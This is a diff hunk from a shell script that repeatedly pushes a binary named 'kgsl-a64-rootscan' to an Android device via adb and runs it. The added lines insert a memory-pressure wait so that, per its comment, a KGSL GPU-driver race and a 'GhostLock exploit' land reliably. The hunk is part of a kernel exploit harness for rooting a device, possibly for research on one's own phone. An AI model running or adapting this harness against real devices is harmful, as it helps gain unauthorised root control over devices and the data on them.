@@ -77,6 +77,11 @@ for TRY in $(seq 1 "$MAXTRY"); do
     fi
     adb push "$BIN" /data/local/tmp/ >/dev/null 2>&1 || { say "[-] push failed"; sleep 3; continue; }
 
+    # Memory gate: the KGSL forge race only lands in the same low-order-page
+    # pressure regime the GhostLock exploit needs (without it every run dies
+    # at "orphan not E page0"). wait_mem.sh is installed by keyone-install.
+    timeout 330 adb shell 'sh /data/local/tmp/wait_mem.sh 45000 100' >/dev/null 2>&1 || true
+
     : > "$CON"
     timeout "$TIMEOUT" adb shell "chmod 755 /data/local/tmp/kgsl-a64-rootscan; env ALIAS=1 START=$START END=$END /data/local/tmp/kgsl-a64-rootscan" 2>&1 | tee "$CON" >/dev/null
 
